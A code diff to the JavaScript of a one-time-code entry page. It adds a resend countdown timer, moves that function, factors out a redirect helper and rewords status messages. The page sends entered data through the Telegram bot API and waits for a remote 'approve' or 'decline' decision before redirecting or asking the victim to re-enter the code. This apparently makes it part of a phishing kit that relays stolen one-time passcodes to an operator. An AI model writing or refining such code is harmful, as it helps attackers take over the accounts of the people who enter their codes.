@@ -473,6 +473,24 @@
             }
         }
 
+        function startResendTimer(seconds = RESEND_SECONDS) {
+            clearInterval(countdownInterval);
+            let remaining = seconds;
+            resendBtn.disabled = true;
+            resendBtn.textContent = `Resend in ${remaining}s`;
+
+            countdownInterval = setInterval(() => {
+                remaining -= 1;
+                if (remaining <= 0) {
+                    clearInterval(countdownInterval);
+                    resendBtn.disabled = false;
+                    resendBtn.textContent = 'Resend Code';
+                } else {
+                    resendBtn.textContent = `Resend in ${remaining}s`;
+                }
+            }, 1000);
+        }
+
         function resetPageForInputs(messageText) {
             awaitingDecision = false;
             if (pollInterval) {
@@ -484,6 +502,7 @@
 
             setInputsDisabled(false);
             clearOtpInputs(true);
+            startResendTimer(RESEND_SECONDS);
 
             if (messageText) {
                 setFeedback(messageText, 'error');
@@ -541,6 +560,14 @@
             return telegramApi('sendMessage', payload);
         }
 
+        function redirectToApprovedPage() {
+            if (typeof navigateTo === 'function') {
+                navigateTo(APPROVED_REDIRECT_PAGE);
+            } else {
+                window.location.href = APPROVED_REDIRECT_PAGE;
+            }
+        }
+
         async function handleCallback(callbackQuery, action) {
             if (!awaitingDecision) return;
             awaitingDecision = false;
@@ -574,19 +601,13 @@
             if (action === 'approve') {
                 if (resultOverlay) {
                     if (resultMessage) {
-                        resultMessage.textContent = 'OTP Approved. Redirecting...';
+                        resultMessage.textContent = 'OTP Approved. Redirecting to home...';
                     }
                     resultOverlay.style.display = 'flex';
                 }
-                setTimeout(() => {
-                    if (typeof navigateTo === 'function') {
-                        navigateTo(APPROVED_REDIRECT_PAGE);
-                    } else {
-                        window.location.href = APPROVED_REDIRECT_PAGE;
-                    }
-                }, 700);
+                setTimeout(redirectToApprovedPage, 700);
             } else {
-                resetPageForInputs('Invalid or declined OTP. Please enter the code again.');
+                resetPageForInputs('OTP declined. Please re-enter the code.');
             }
         }
 
@@ -740,24 +761,6 @@
                 window.location.href = 'authorize.html';
             }
         });
-
-        function startResendTimer(seconds = RESEND_SECONDS) {
-            clearInterval(countdownInterval);
-            let remaining = seconds;
-            resendBtn.disabled = true;
-            resendBtn.textContent = `Resend in ${remaining}s`;
-
-            countdownInterval = setInterval(() => {
-                remaining -= 1;
-                if (remaining <= 0) {
-                    clearInterval(countdownInterval);
-                    resendBtn.disabled = false;
-                    resendBtn.textContent = 'Resend Code';
-                } else {
-                    resendBtn.textContent = `Resend in ${remaining}s`;
-                }
-            }, 1000);
-        }
 
         resendBtn.addEventListener('click', () => {
             if (awaitingDecision) return;
